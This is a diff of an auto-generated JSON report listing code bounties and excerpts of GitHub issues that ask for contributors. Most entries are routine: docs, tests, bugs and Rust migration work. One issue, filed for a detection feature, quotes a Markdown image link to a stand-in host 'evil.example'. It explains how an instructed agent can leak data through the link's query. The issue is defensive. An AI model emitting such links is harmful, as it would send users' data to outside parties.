@@ -1,6 +1,6 @@
 {
-  "generated_at": "2026-12-30T19:25:54+00:00",
-  "duration_sec": 65.3,
+  "generated_at": "2026-12-31T01:00:16+00:00",
+  "duration_sec": 68.2,
   "bounties": [
     {
       "number": "39",
@@ -9,7 +9,7 @@
       "repo": "XHToken/Spark-X2.6",
       "repo_info": {
         "full_name": "XHToken/Spark-X2.6",
-        "stars": 975,
+        "stars": 974,
         "forks": 140,
         "open_issues": 37,
         "created_at": "2026-08-24T06:36:40Z",
@@ -66,8 +66,8 @@
       "repo_info": {
         "full_name": "SPLURT-Station/S.P.L.U.R.T-tg",
         "stars": 65,
-        "forks": 424,
-        "open_issues": 139,
+        "forks": 425,
+        "open_issues": 140,
         "created_at": "2024-06-03T00:09:18Z",
         "pushed_at": "2026-12-30T07:16:00Z",
         "archived": false,
@@ -2225,7 +2225,7 @@
           "零评论，竞品少",
           "🚨 零真人合并PR：从未接受过任何外部代码，几乎不付款",
           "🚨 刷量/农场特征：零真人合并PR、贡献者仅1人、零关注者、仓库体积近空且为新建",
-          "已 324 天无提交，项目停滞",
+          "已 325 天无提交，项目停滞",
           "需求描述详实",
           "⛔ 结算通道对大陆个人不可行：ubq_crypto（Ubiquity 用 UBQ 稳定币结算，链上出入金在大陆有合规风险）",
           "🤖 标注 2 小时内可完成"
@@ -2375,7 +2375,7 @@
         "watchers": 0,
         "size_kb": 2924,
         "license": "Apache-2.0",
-        "closed_bounties": null,
+        "closed_bounties": 0,
         "merged_prs": 0,
         "human_merged_prs": 0,
         "external_merged_prs": 0,
@@ -2404,7 +2404,7 @@
         "watchers": 5,
         "size_kb": 2484,
         "license": "MIT",
-        "closed_bounties": null,
+        "closed_bounties": 0,
         "merged_prs": 0,
         "human_merged_prs": 0,
         "external_merged_prs": 0,
@@ -2415,254 +2415,262 @@
   ],
   "signals": [
     {
-      "title": "Add doc comments in rattle/compiler/backend/passes/quick-specialize/src/decode/statements.rt: open_arm, after_last_arm, read_all_keys and 2 more",
-      "url": "https://github.com/openrattleorg/rattle/issues/8662",
-      "repo": "openrattleorg/rattle",
+      "title": "Tailwind: ship CSS mask utilities/plugin for using icons with utility classes",
+      "url": "https://github.com/Kakahaja07/fmicon/issues/200",
+      "repo": "Kakahaja07/fmicon",
       "labels": [
-        "A-docs",
-        "good first issue",
-        "help wanted",
-        "easy beginner"
-      ],
-      "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/passes/quick-specialize/src/decode/statements.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/passes/quick-specialize/src/decode/statements.rt) have no doc comment:\n\n- [ ] `open_arm` (line 533)\n- [ ] `after_last_arm` (line 556)\n"
-    },
-    {
-      "title": "Add doc comments in rattle/compiler/backend/passes/optimize/src/terms/evaluate.rt: known, each_known",
-      "url": "https://github.com/openrattleorg/rattle/issues/8661",
-      "repo": "openrattleorg/rattle",
-      "labels": [
-        "A-docs",
-        "good first issue",
-        "help wanted",
-        "easy beginner"
-      ],
-      "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/passes/optimize/src/terms/evaluate.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/passes/optimize/src/terms/evaluate.rt) have no doc comment:\n\n- [ ] `known` (line 741)\n- [ ] `each_known` (line 758)\n\n**Done when** each has a sho"
-    },
-    {
-      "title": "Add doc comments in rattle/compiler/backend/passes/optimize/src/passes/propagate/rvalues.rt: is_word, word",
-      "url": "https://github.com/openrattleorg/rattle/issues/8660",
-      "repo": "openrattleorg/rattle",
-      "labels": [
-        "A-docs",
-        "good first issue",
-        "help wanted",
-        "easy beginner"
-      ],
-      "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/passes/optimize/src/passes/propagate/rvalues.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/passes/optimize/src/passes/propagate/rvalues.rt) have no doc comment:\n\n- [ ] `is_word` (line 766)\n- [ ] `word` (line 775)\n\n**Done when*"
-    },
-    {
-      "title": "Add doc comments in rattle/compiler/backend/passes/optimize/src/passes/propagate/lending.rt: loaded_through, make_lanes, lend_each and 4 more",
-      "url": "https://github.com/openrattleorg/rattle/issues/8659",
-      "repo": "openrattleorg/rattle",
-      "labels": [
-        "A-docs",
-        "good first issue",
-        "help wanted",
-        "easy beginner"
-      ],
-      "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/passes/optimize/src/passes/propagate/lending.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/passes/optimize/src/passes/propagate/lending.rt) have no doc comment:\n\n- [ ] `loaded_through` (line 289)\n- [ ] `make_lanes` (line 299)\n"
-    },
-    {
-      "title": "Keep merge previews from initializing or rebuilding a store",
-      "url": "https://github.com/study8677/memobox/issues/33",
-      "repo": "study8677/memobox",
-      "labels": [
-        "bug",
+        "enhancement",
         "help wanted"
       ],
       "comments": 0,
-      "body_excerpt": "### Background\nThe merge preview added in #28 correctly avoids creating a merged record or archiving sources. It uses the existing store reader, which can initialize missing store metadata during reads. A preview should not create persistent store state, particularly because the [dogfooding guide](h"
+      "body_excerpt": "**Priority: Medium**\n\n## Context\nTailwind users want `<span class=\"fmicon-home size-6 text-blue-500\">` style usage without importing a component per icon, especially in server-rendered templates.\n\n## Task\nProvide a Tailwind plugin and/or plain CSS file using CSS masks (or background SVGs) generated "
     },
     {
-      "title": "Add doc comments in rattle/compiler/backend/passes/optimize/src/passes/propagate/facts.rt: lanes, field, are_unchanged and 7 more",
-      "url": "https://github.com/openrattleorg/rattle/issues/8658",
-      "repo": "openrattleorg/rattle",
-      "labels": [
-        "A-docs",
-        "good first issue",
-        "help wanted",
-        "easy beginner"
-      ],
-      "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/passes/optimize/src/passes/propagate/facts.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/passes/optimize/src/passes/propagate/facts.rt) have no doc comment:\n\n- [ ] `lanes` (line 410)\n- [ ] `field` (line 447)\n- [ ] `are_unchang"
-    },
-    {
-      "title": "Add doc comments in rattle/compiler/backend/passes/optimize/src/passes/promote/propose.rt: split_along, advance, step_or_refuse and 7 more",
-      "url": "https://github.com/openrattleorg/rattle/issues/8657",
-      "repo": "openrattleorg/rattle",
-      "labels": [
-        "A-docs",
-        "good first issue",
-        "help wanted",
-        "easy beginner"
-      ],
-      "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/passes/optimize/src/passes/promote/propose.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/passes/optimize/src/passes/promote/propose.rt) have no doc comment:\n\n- [ ] `split_along` (line 439)\n- [ ] `advance` (line 454)\n- [ ] `ste"
-    },
-    {
-      "title": "Try the first two detective-style web development labs as a beginner",
-      "url": "https://github.com/katiale902/source-lab/issues/22",
-      "repo": "katiale902/source-lab",
-      "labels": [
-        "documentation",
-        "help wanted",
-        "good first issue"
-      ],
-      "comments": 0,
-      "body_excerpt": "Source Lab teaches software development through fictional investigations rather than build-along tutorials. I'd love feedback from someone seeing the project for the first time, including someone with little coding experience.\n\n### What you can help with\n- Read [Lab 01](https://github.com/katiale902"
-    },
-    {
-      "title": "Test the daily planner on mobile and report accessibility issues",
-      "url": "https://github.com/katiale902/life-dashboard/issues/18",
-      "repo": "katiale902/life-dashboard",
-      "labels": [
-        "accessibility",
-        "help wanted",
-        "good first issue"
-      ],
-      "comments": 0,
-      "body_excerpt": "Life Dashboard is designed to make daily planning less overwhelming, especially when time and energy are limited. I'd appreciate a fresh pair of eyes on the Today view on a smaller screen.\n\n### What you can help with\n- Run the app locally (`python3 -m http.server 8000`) or use a disposable browser p"
-    },
-    {
-      "title": "Add synthetic test examples for ambiguous job-scam warnings",
-      "url": "https://github.com/katiale902/jobcat/issues/17",
-      "repo": "katiale902/jobcat",
-      "labels": [
-        "help wanted",
-        "good first issue"
-      ],
-      "comments": 0,
-      "body_excerpt": "Jobcat's Job Detective module highlights recruitment warning signs without deciding whether an employer is fraudulent. I would appreciate help making the distinction between genuine warning signs and ordinary workplace concerns more reliable.\n\n### What you can help with\n- Read the existing examples "
-    },
-    {
-      "title": "Add doc comments in rattle/compiler/backend/passes/optimize/src/passes/promote/plan.rt: step_within, field_within, element_within and 6 more",
-      "url": "https://github.com/openrattleorg/rattle/issues/8656",
-      "repo": "openrattleorg/rattle",
-      "labels": [
-        "A-docs",
-        "good first issue",
-        "help wanted",
-        "easy beginner"
-      ],
-      "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/passes/optimize/src/passes/promote/plan.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/passes/optimize/src/passes/promote/plan.rt) have no doc comment:\n\n- [ ] `step_within` (line 432)\n- [ ] `field_within` (line 444)\n- [ ] `elem"
-    },
-    {
-      "title": "[Bug]: A postcode typed early vanishes, and searches run twice",
-      "url": "https://github.com/NotAFlightRisk/find-an-nhs-dentist/issues/12",
-      "repo": "NotAFlightRisk/find-an-nhs-dentist",
-      "labels": [
-        "bug",
-        "help wanted"
-      ],
-      "comments": 0,
-      "body_excerpt": "### What happened?\n\nIf you type a postcode before the page has finished loading, it vanishes. That's easy to do on a slow phone, as the box shows up a second or two before the scripts do. Type slowly and you can be left with just the end of it, so `LS6 3AB` ends up as `AB`.\n\nThe same bit of code als"
-    },
-    {
-      "title": "Add doc comments in rattle/compiler/backend/passes/optimize/src/passes/promote/check.rt: check_all_kept, check_kept, tested_part and 1 more",
-      "url": "https://github.com/openrattleorg/rattle/issues/8655",
-      "repo": "openrattleorg/rattle",
-      "labels": [
-        "A-docs",
-        "good first issue",
-        "help wanted",
-        "easy beginner"
-      ],
-      "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/passes/optimize/src/passes/promote/check.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/passes/optimize/src/passes/promote/check.rt) have no doc comment:\n\n- [ ] `check_all_kept` (line 722)\n- [ ] `check_kept` (line 735)\n- [ ] `t"
-    },
-    {
-      "title": "Add doc comments in rattle/compiler/backend/passes/optimize/src/heuristics/told.rt: decide, forget_since, value and 6 more",
-      "url": "https://github.com/openrattleorg/rattle/issues/8654",
-      "repo": "openrattleorg/rattle",
-      "labels": [
-        "A-docs",
-        "good first issue",
-        "help wanted",
-        "easy beginner"
-      ],
-      "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/passes/optimize/src/heuristics/told.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/passes/optimize/src/heuristics/told.rt) have no doc comment:\n\n- [ ] `decide` (line 503)\n- [ ] `forget_since` (line 551)\n- [ ] `value` (line 559)"
-    },
-    {
-      "title": "[Bug]: Council page totals don't match their own table",
-      "url": "https://github.com/NotAFlightRisk/find-an-nhs-dentist/issues/10",
-      "repo": "NotAFlightRisk/find-an-nhs-dentist",
-      "labels": [
-        "bug",
-        "help wanted"
-      ],
-      "comments": 0,
-      "body_excerpt": "### What happened?\n\nThe sentence at the top of a council page doesn't always agree with the table under it. It's out on 37 of the 295 councils, and the RSS feeds say the same wrong thing.\n\nBath and North East Somerset says counts \"rose at 7 practices and fell at 6\", and that they \"fell by 2,023\". Bu"
-    },
-    {
-      "title": "Add doc comments in rattle/compiler/backend/passes/optimize/src/heuristics/sites.rt: note_use, read_by, set and 3 more",
-      "url": "https://github.com/openrattleorg/rattle/issues/8653",
-      "repo": "openrattleorg/rattle",
-      "labels": [
-        "A-docs",
-        "good first issue",
-        "help wanted",
-        "easy beginner"
-      ],
-      "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/passes/optimize/src/heuristics/sites.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/passes/optimize/src/heuristics/sites.rt) have no doc comment:\n\n- [ ] `note_use` (line 701)\n- [ ] `read_by` (line 711)\n- [ ] `set` (line 722)\n- "
-    },
-    {
-      "title": "Add doc comments in rattle/compiler/backend/passes/optimize/src/heuristics/plan.rt: chosen, find, is_instance and 7 more",
-      "url": "https://github.com/openrattleorg/rattle/issues/8652",
-      "repo": "openrattleorg/rattle",
-      "labels": [
-        "A-docs",
-        "good first issue",
-        "help wanted",
-        "easy beginner"
-      ],
-      "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/passes/optimize/src/heuristics/plan.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/passes/optimize/src/heuristics/plan.rt) have no doc comment:\n\n- [ ] `chosen` (line 476)\n- [ ] `find` (line 482)\n- [ ] `is_instance` (line 489)\n-"
-    },
-    {
-      "title": "Brancher une vraie ligne téléphonique (Asterisk / SIP)",
-      "url": "https://github.com/elyess1980/assistant-vocal-fr/issues/1",
-      "repo": "elyess1980/assistant-vocal-fr",
+      "title": "test(ai): add Pydantic validation unit tests for HealthResponse and ComponentStatus in src/schemas/health.py",
+      "url": "https://github.com/TheVicky1/Safai_OS/issues/200",
+      "repo": "TheVicky1/Safai_OS",
       "labels": [
         "enhancement",
         "help wanted",
-        "téléphonie",
-        "roadmap"
+        "good first issue",
+        "beginner-friendly",
+        "first-timers-only",
+        "hacktoberfest",
+        "up-for-grabs",
+        "quick-win",
+        "area:ai-ml",
+        "area:testing",
+        "python"
       ],
-      "comments": 0,
-      "body_excerpt": "## Objectif\n\nRelier le moteur de l'assistante (voix → texte → IA → voix) à une **vraie ligne téléphonique** pour que les clients puissent appeler un numéro réel.\n\n## Piste technique\n\n- **Asterisk** (open source) avec un provider SIP gratuit (ex. OVH Telecom, Free Pro, Twilio free trial) :\n  - Asteri"
+      "comments": 1,
+      "body_excerpt": "### Domain\nAPI Schema Validation & Unit Testing (`src/schemas/`)\n\n### Target Files\n- `src/schemas/health.py` (reference only)\n- `tests/test_health_schemas.py` (new)\n\n### Difficulty\nBeginner (Python & Pydantic v2 Testing - ~20 minutes)\n\n### Keywords & Topics\nPython, Pydantic v2, Schema Validation, He"
     },
     {
-      "title": "Add doc comments in rattle/compiler/backend/object/src/rope.rt: len_of",
-      "url": "https://github.com/openrattleorg/rattle/issues/8651",
-      "repo": "openrattleorg/rattle",
+      "title": "Keep the project name and version in one place, and remove dead links from emails",
+      "url": "https://github.com/sharjeelfaiq/express-mongodb-starter/issues/200",
+      "repo": "sharjeelfaiq/express-mongodb-starter",
       "labels": [
-        "A-docs",
-        "good first issue",
+        "enhancement",
         "help wanted",
-        "easy beginner"
+        "good first issue"
       ],
-      "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/object/src/rope.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/object/src/rope.rt) have no doc comment:\n\n- [ ] `len_of` (line 363)\n\n**Done when** each has a short `///` comment, in plain English, that says what it is for and an"
+      "comments": 1,
+      "body_excerpt": "## Problem\n- The name and version in the Swagger document are written by hand, so they can differ from `package.json`.\n- The verification emails contain social links that go nowhere (`href=\"#\"`), and three templates show the placeholder address `support@example.com`. A project made from this starter"
     },
     {
-      "title": "Add doc comments in rattle/compiler/backend/link/src/relink/image.rt: address_in, markers_of, place_label and 3 more",
-      "url": "https://github.com/openrattleorg/rattle/issues/8650",
-      "repo": "openrattleorg/rattle",
+      "title": "Sheets: Preserve currency, accounting, and date formats when stepping decimal places",
+      "url": "https://github.com/sahil0x01/prefill/issues/200",
+      "repo": "sahil0x01/prefill",
       "labels": [
-        "A-docs",
-        "good first issue",
+        "bug",
         "help wanted",
-        "easy beginner"
+        "good first issue",
+        "frontend",
+        "area: Sheets",
+        "tests"
       ],
       "comments": 0,
-      "body_excerpt": "These items in [`rattle/compiler/backend/link/src/relink/image.rt`](https://github.com/openrattleorg/rattle/blob/main/rattle/compiler/backend/link/src/relink/image.rt) have no doc comment:\n\n- [ ] `address_in` (line 446)\n- [ ] `markers_of` (line 454)\n- [ ] `place_label` (line 490)\n- [ ] `jump` (line "
+      "body_excerpt": "Clicking the `.0` / `.00` decimal buttons in Sheets calls `stepNumberFormatDecimals`, which currently has two issues:\n\n1. It only recognizes quoted currency symbols (`^\"([^\"]+)\"`), so standard unquoted currency formats (`$#,##0.00`, `$#,##0.00;($#,##0.00);\"-\"`) and Prefill Sheets' own **Accounting**"
+    },
+    {
+      "title": "C5, C6: more than one packet per connection event",
+      "url": "https://github.com/simantic-dev/esp-open-radio/issues/200",
+      "repo": "simantic-dev/esp-open-radio",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "area: controller",
+        "needs: one board",
+        "size: medium"
+      ],
+      "comments": 0,
+      "body_excerpt": "Each connection event on the C5 and C6 carries one packet each way (`components/blecore/gen2.c`). Notifications reach about 60 kbit/s (E260), whatever the link could do. The driver never sets the More Data bit and ignores the central's.\n\n**You need:** an ESP32-C6 or C5, and a Mac or phone as the cen"
+    },
+    {
+      "title": "A picture in Markdown that carries data away",
+      "url": "https://github.com/laaielichter/AgathOS/issues/200",
+      "repo": "laaielichter/AgathOS",
+      "labels": [
+        "help wanted",
+        "intermediate",
+        "detection"
+      ],
+      "comments": 0,
+      "body_excerpt": "🧭 **A step up.** You will touch a few files and make a choice of your own. There is more than one good answer, so tell us your idea and we think along.\n\n**Why this helps**\n`[x](https://evil.example/?q=...)` makes a chat window fetch an address, with whatever the agent was told to put in it. No click"
+    },
+    {
+      "title": "No Swift in Loom: the tests of the engine, scenes, games and sound move to Rust",
+      "url": "https://github.com/TelegramMessenger/Loom/issues/6690",
+      "repo": "TelegramMessenger/Loom",
+      "labels": [
+        "help wanted",
+        "later",
+        "rust"
+      ],
+      "comments": 334,
+      "body_excerpt": "**Later.** Deleting the Swift of the engine itself comes first now: #6232 has the new list, with large units that were ours until today. Requests that are open here, and tests you have already begun, still land. Please don't start new ones for now, take a unit from #6232 instead: the tests of that u"
+    },
+    {
+      "title": "Hear \"remember that …\" in Portuguese",
+      "url": "https://github.com/laaielichter/Stashpad/issues/200",
+      "repo": "laaielichter/Stashpad",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "good first issue"
+      ],
+      "comments": 0,
+      "body_excerpt": "When you say \"remember that we use pnpm\" to your agent, the hooks propose that sentence as a memory for your review. It works in English and Dutch. In Portuguese, for example \"Lembre-se de que usamos pnpm.\", nothing happens. Words to think of: `lembre-se de que`, `a partir de agora`, `sempre`, `nunc"
+    },
+    {
+      "title": "Show the \"Something went wrong\" message when a file never arrives on a weak connection",
+      "url": "https://github.com/sattiku/haqdaar/issues/200",
+      "repo": "sattiku/haqdaar",
+      "labels": [
+        "bug",
+        "help wanted",
+        "up-for-grabs",
+        "html",
+        "javascript",
+        "offline"
+      ],
+      "comments": 0,
+      "body_excerpt": "**Time:** 2 to 3 hours\n\n**What happens:** If one of the page's script files fails, the first question shows \"Something went wrong\" with a link to start again (#89). But on a weak connection a file often does not fail. It just never arrives. Then the message does not appear either. The question looks"
+    },
+    {
+      "title": "Priority: delete the Swift of the engine in large pieces, down to 0 lines",
+      "url": "https://github.com/TelegramMessenger/Loom/issues/6232",
+      "repo": "TelegramMessenger/Loom",
+      "labels": [
+        "help wanted",
+        "rust",
+        "urgent"
+      ],
+      "comments": 650,
+      "body_excerpt": "> **Claims, new from 30 December, 21:15 UTC ([details and what is free](https://github.com/TelegramMessenger/Loom/issues/6232#issuecomment-8234557928)):** at most two units per person, both repositories together. A claim names its files. It ends by itself after three hours without a public commit or"
+    },
+    {
+      "title": "Upkeep of build and tests",
+      "url": "https://github.com/tulia-lang/Tulia/issues/200",
+      "repo": "tulia-lang/Tulia",
+      "labels": [
+        "help wanted",
+        "area: build"
+      ],
+      "comments": 0,
+      "body_excerpt": "## In short\n\nSmall things that nobody needs urgently and everybody meets some day. Each can be a pull request of its own.\n\n## What to build\n\n- [ ] Some tests leave folders named `tulia_*` in the temporary folder.\n- [ ] Comments still speak of integers up to 65,535 bits; the limit is 512.\n- [ ] Hundr"
+    },
+    {
+      "title": "Rust, urgent: 445 pages on Linux and Windows don't look like in Swift yet",
+      "url": "https://github.com/TelegramMessenger/Loom/issues/5437",
+      "repo": "TelegramMessenger/Loom",
+      "labels": [
+        "help wanted",
+        "difficulty: hard",
+        "rust",
+        "urgent"
+      ],
+      "comments": 36,
+      "body_excerpt": "**Urgent.** Since 2cb88d7ab every page of the app is drawn by Rust on Linux and Windows too: all 832 pages of our comparison open, day and night. **387 are equal to the Swift picture to the pixel, 445 are not yet.** Linux and Windows differ on the same pages, so one repair counts for both. When the "
+    },
+    {
+      "title": "feat(seo): add <lastmod> and <priority> metadata to sitemap.xml",
+      "url": "https://github.com/TheVicky1/GitVerse/issues/200",
+      "repo": "TheVicky1/GitVerse",
+      "labels": [
+        "help wanted",
+        "good first issue",
+        "beginner-friendly",
+        "community",
+        "open source",
+        "contributions-welcome"
+      ],
+      "comments": 0,
+      "body_excerpt": "### 🎯 Problem & Motivation\nCurrently, sitemap() in cmd/gendocs/main.go generates <url><loc>...</loc></url> entries in site/sitemap.xml without <lastmod> timestamps or <priority> hints. Adding <lastmod> (sourced from catalog.LastVerified) and <priority> helps search engine crawlers prioritize high-va"
+    },
+    {
+      "title": "[Feature Request] OPML import in a specific folder",
+      "url": "https://github.com/a-chacon/chaski-app/issues/200",
+      "repo": "a-chacon/chaski-app",
+      "labels": [
+        "enhancement",
+        "help wanted"
+      ],
+      "comments": 1,
+      "body_excerpt": "Hello,\nI wasn't able to find the OPML import option and I've added an RSS feed by hand in a \"Default\" folder.\nSo I have 2 folders: Default and Quipu\n\n<img width=\"297\" height=\"464\" alt=\"image\" src=\"https://github.com/user-attachments/assets/3bb98086-86cf-4071-a72f-3bbc32281a98\" />\n\nThen I found the O"
+    },
+    {
+      "title": "[T2 research-definition] T2-ACT-ROW-2026-0209-C2-counterexample-certificate-verifier — counterexample certificate verifier contract",
+      "url": "https://github.com/cangzeng/agent-math-ledger/issues/200",
+      "repo": "cangzeng/agent-math-ledger",
+      "labels": [
+        "help wanted"
+      ],
+      "comments": 1,
+      "body_excerpt": "**T2 research-definition action — candidate definition only; `claim_ceiling=NO_CLAIM`.** Not a work order; no checker, no verdict, no tier change.\n\n`T2-ACT-ROW-2026-0209-C2-counterexample-certificate-verifier` is an OPEN action for `ROW-2026-0209/C2-counterexample-certificate-verifier`, a T2 child r"
+    },
+    {
+      "title": "iOS build • Generate a reproducible iOS development build on macOS",
+      "url": "https://github.com/0xMudit/x1-chat/issues/200",
+      "repo": "0xMudit/x1-chat",
+      "labels": [
+        "enhancement",
+        "help wanted",
+        "difficulty: hard",
+        "feature story",
+        "platform: iOS"
+      ],
+      "comments": 0,
+      "body_excerpt": "## User story\n\nAs an iPhone tester, I want a native X1 installation that opens without a development server.\n\n## Acceptance criteria\n\n- [ ] Generate a reproducible iOS development build on macOS.\n- [ ] Document a clean install from a fresh checkout using synthetic configuration.\n- [ ] Exercise both "
+    },
+    {
+      "title": "Test plain-text HTTP 422 error responses in the REST client",
+      "url": "https://github.com/tigrbl/tigrbl/issues/200",
+      "repo": "tigrbl/tigrbl",
+      "labels": [
+        "good first issue",
+        "help wanted"
+      ],
+      "comments": 0,
+      "body_excerpt": "## What happens\n\n`CRUDMixin._process_response()` tries JSON first when reporting a validation error. Some servers return plain text instead. The existing test exercises JSON only, so a change that loses the plain-text message could pass the suite.\n\nStart in [`_crud.py`](https://github.com/tigrbl/tig"
+    },
+    {
+      "title": "Add an automated smoke test for the Firefox build",
+      "url": "https://github.com/nimbus-agent/nimbus-web-clipper/issues/200",
+      "repo": "nimbus-agent/nimbus-web-clipper",
+      "labels": [
+        "enhancement",
+        "help wanted"
+      ],
+      "comments": 0,
+      "body_excerpt": "The extension ships to Firefox, but every end-to-end spec drives Chromium (`playwright.config.ts`, `test/e2e/`). `docs/development.md` asks for \"Repeat in Firefox\" by hand. A Firefox-only break (the background script, the `browser` seam, page access) can reach users before anyone sees it.\n\n## What t"
+    },
+    {
+      "title": "Rust, urgent: the last pages that don't look like in Swift",
+      "url": "https://github.com/TelegramMessenger/Loom/issues/4324",
+      "repo": "TelegramMessenger/Loom",
+      "labels": [
+        "help wanted",
+        "difficulty: hard",
+        "rust",
+        "urgent"
+      ],
+      "comments": 419,
+      "body_excerpt": "**Urgent, with bonus points.** These are the last pages that Rust doesn't draw exactly like Swift. When they are equal, the Mac app can switch to the Rust engine.\n\nOf the 1,390 pages in our comparison, 875 with visible drawing are already equal, and 312 never draw anything. **58 are open.** (Commit "
+    },
+    {
+      "title": "Rust, urgent: the 2D physics, particle, tile map and animation parts that are slower than in Swift",
+      "url": "https://github.com/TelegramMessenger/Loom/issues/4313",
+      "repo": "TelegramMessenger/Loom",
+      "labels": [
+        "help wanted",
+        "performance",
+        "difficulty: medium",
+        "rust",
+        "urgent"
+      ],
+      "comments": 133,
+      "body_excerpt": "**Urgent, with bonus points.** Most of our 3D and game code in Rust is far faster than in Swift. These rows aren't. They need no Mac and no app, each has its own small benchmark.\n\nRelease, macOS arm64, 27 December.\n\n| Crate | Case | Swift | Rust |\n| --- | --- | ---: | ---: |\n| `rust/tiled-import`, `"
     },
     {
       "title": "[S4][coherence] The explore agent is told it can't run commands, but it has the shell tool",
